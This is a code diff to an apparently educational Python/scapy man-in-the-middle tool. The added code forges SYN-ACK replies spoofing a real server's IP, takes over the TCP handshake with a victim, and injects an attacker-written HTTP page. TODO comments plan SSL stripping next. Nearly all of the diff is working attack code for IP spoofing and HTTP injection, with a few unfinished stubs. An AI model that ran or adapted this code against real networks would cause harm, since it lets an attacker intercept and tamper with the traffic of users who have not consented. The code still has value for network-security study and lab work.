@@ -1,16 +1,16 @@
-from dataclasses import dataclass
 from typing import Optional
 
 from scapy.all import sniff
 from scapy.arch import get_if_hwaddr
-from scapy.layers.http import HTTP, RESPONSE_HEADERS, HTTPResponse
-from scapy.layers.inet import IP, TCP
+from scapy.layers.http import HTTP, RESPONSE_HEADERS, HTTPResponse, HTTPRequest
+from scapy.layers.inet import IP, TCP, UDP
 from scapy.layers.l2 import getmacbyip, Ether
-from scapy.packet import Packet
+from scapy.packet import Packet, Raw
 from scapy.plist import PacketList
-from scapy.sendrecv import send, AsyncSniffer, sendp
+from scapy.sendrecv import send, AsyncSniffer, sendp, sr, sr1
+from datastructures import *
 
-import socket
+import socket, secrets
 
 HTTP_PORTS = [80, 8080]
 HTTPS_PORTS = [443, 8443]
@@ -19,12 +19,7 @@ iface = "eth0" # TODO: Make this changeable, e.g. from args
 own_mac = get_if_hwaddr(iface)
 
 handling = set()
-
-@dataclass(frozen=True)
-class SocketData:
-    ip: str
-    port: int
-
+connections: dict[tuple[SocketData, SocketData], Connection] = {}
 
 def listen_for_tcp_port_80(count=1) -> PacketList:
     pkt = sniff(
@@ -118,6 +113,111 @@ def transmit_to_real_destination(pkt: Packet) -> None:
     print(f"sending on {dest_mac}")
     sendp(to_send, iface=iface)
 
+# def create_connection(victim: SocketData, server: SocketData) -> Connection:
+#     sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+#     sock.connect(())
+#     # server.setsockopt(socket.SOL_IP, socket.IP_TRANSPARENT, 1)
+#     server.bind((host, port))
+
+def is_tcp_syn(pkt: Packet) -> bool:
+    return bool(pkt.haslayer(TCP) and pkt.haslayer(IP) and pkt[TCP].flags == "S")
+
+def handle_syn(pkt: Packet) -> None:
+    # Open connection with real server and act as server to victim
+    victim = SocketData(pkt[IP].src, pkt[IP].sport)
+    server = SocketData(pkt[IP].dst, pkt[IP].dport)
+
+    print(f"Handling syn from {victim}")
+
+    pair = (victim, server)
+    if pair in connections:
+        return
+
+    seq_to_vic = secrets.randbits(32) # Pick a random sequence number to send to victim
+    # Create the connection
+    connection = Connection(
+        victim=victim,
+        server=server,
+        seq_to_victim=seq_to_vic,
+        seq_from_victim=pkt[TCP].seq + 1 # Already account for increment by syn ack
+    )
+    connections[pair] = connection
+
+    print(f"Sending syn ack to {victim}")
+    # Send sync ack to victim and wait for its response
+    syn_ack = (
+        IP(dst=victim.ip, src=server.ip) # Set source ip otherwise client will reset as source is not the expected IP
+        / TCP(sport=server.port, dport=victim.port, seq=seq_to_vic, ack=connection.seq_from_victim, flags="SA")
+    )
+
+    # sr1 = send_receive 1 pkt
+    ack = sr1(syn_ack, verbose=False, iface=iface)
+    print(f"Received from {victim}: {ack}")
+
+    # Check sequence numbers
+    if ack and ack.haslayer(TCP) and ack[TCP].flags == "A":
+        if ack[TCP].seq == connection.seq_from_victim and ack[TCP].ack == seq_to_vic + 1:
+            connection.seq_to_victim += 1
+            print(f"Completed handshake with {victim}")
+        else:
+            print(f"Incorrect ack/seq numbers from {victim}, sending reset")
+            reset_pkt = (
+                IP(dst=victim.ip, src=server.ip)
+                / TCP(sport=server.port, dport=victim.port, seq=ack[TCP].ack, ack=0, flags="R")
+            )
+            send(reset_pkt, iface=iface)
+            connections.pop(pair)
+            return
+
+
+def handle_http(pkt: Packet, connection: Connection):
+    if not pkt.haslayer(TCP) or not pkt.haslayer(IP) or not pkt.haslayer(HTTPRequest):
+        print("Was requested to handle HTTP but packet did not have TCP/IP/HTTPRequest, ignoring...")
+        pkt.summary()
+        return
+
+    ip_pkt = pkt[IP]
+    tcp_pkt = pkt[TCP]
+
+    if tcp_pkt.dport not in HTTP_PORTS:
+        print(f"Improper port from {connection.victim=}<->{connection.server=}")
+        return
+
+    req = pkt[HTTPRequest]
+
+    if req.Method == b"GET":
+        print("Creating page....")
+        html = """
+            <html>
+                <p>Hello, from attacker >:)</p>
+            </html>
+            """
+        encoded = html.encode()
+        response = (
+            "HTTP/1.1 200 OK\r\n"
+            "Content-Type: text/html; charset=utf-8\r\n"
+            f"Content-Length: {len(encoded)}\r\n\r\n"
+        ).encode() + encoded
+
+        # Update seq and ack
+        connection.seq_to_victim = tcp_pkt.ack
+        connection.seq_from_victim = tcp_pkt.seq + len(bytes(tcp_pkt.payload))
+
+        print("Created response and updated ack/seq, now sending the very evil page")
+        send(
+            IP(src=connection.server.ip, dst=connection.victim.ip) /
+            TCP(sport=connection.server.port,
+                dport=connection.victim.port,
+                seq=connection.seq_to_victim,
+                ack=connection.seq_from_victim,
+                flags="PA"
+            ) /
+            Raw(load=response)
+        )
+
+        # Update for the next seq num
+        connection.seq_to_victim += len(response)
+
 
 def handle_sniffed_packet(pkt: Packet) -> None:
     if not pkt.haslayer(TCP) or not pkt.haslayer(IP):
@@ -141,6 +241,17 @@ def handle_sniffed_packet(pkt: Packet) -> None:
         # Swap victim and server if source was an HTTP(S) port
         server, victim = victim, server
 
+    if is_tcp_syn(pkt):
+        handle_syn(pkt)
+        return
+
+    handle_http(pkt, connections[(victim, server)])
+
+    # TODO: Continue with ssl stripping, e.g. with the previous code below
+    # TODO: Remove demo code and clean up
+    # TODO: Handle connection closures
+    # TODO: Maybe multi-threading or async?
+    return
     if is_https_redirect(pkt):
         if (victim, server) not in handling:
             print(f"Starting ssl-stripping for ({victim=}, {server=})")
